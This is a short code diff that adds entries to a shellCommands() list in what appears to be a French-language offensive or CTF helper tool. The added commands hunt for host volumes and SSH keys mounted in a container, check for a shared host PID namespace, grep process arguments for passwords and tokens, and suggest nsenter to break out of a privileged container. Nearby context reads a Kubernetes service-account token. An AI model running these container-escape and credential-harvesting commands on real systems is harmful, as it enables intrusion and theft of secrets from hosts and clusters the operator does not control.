@@ -217,6 +217,12 @@ function shellCommands() {
       `Docker et Kubernetes : CDK (binaire « cdk » dans le dossier servi, ${base}) cherche les failles du conteneur`],
     ["Jeton K8s", "cat /var/run/secrets/kubernetes.io/serviceaccount/token; echo; cat /var/run/secrets/kubernetes.io/serviceaccount/namespace",
       "Jeton du compte de service du pod : colle-le dans « API Kubernetes (kubectl) » (Énumération) pour voir ses droits"],
+    ["Monts hôte", "mount 2>/dev/null | grep -vE 'overlay|proc|sysfs|tmpfs|cgroup|mqueue|devpts|securityfs|hugetlbfs|/etc/(resolv.conf|hostname|hosts)'; "
+      + "echo '--- passerelle (hote) :'; ip route 2>/dev/null | grep default",
+      "Volumes de l'hôte montés dans le conteneur : un dossier de l'hôte (/root, /home…) monté ici donne souvent user.txt ou une clé SSH. cd dedans et lis-les. La passerelle est l'hôte (pivot/SSH)."],
+    ["PID hôte", "cat /proc/1/comm; grep -qE 'systemd|init' /proc/1/comm && echo '[!] espace de noms PID partage avec hote (--pid=host)'; "
+      + "ps -eo pid,user,args 2>/dev/null | grep -iE 'pass|token|-p ' | head",
+      "PID 1 = init de l'hôte : les processus de l'hôte sont visibles (leurs arguments/environnement contiennent souvent un mot de passe). Si le conteneur est privilégié : nsenter --target 1 --mount --pid -- /bin/bash"],
     ["Ctrl-C", "\x03", "Envoie Ctrl-C (seulement après le PTY, sinon le shell meurt)"],
   ];
 }
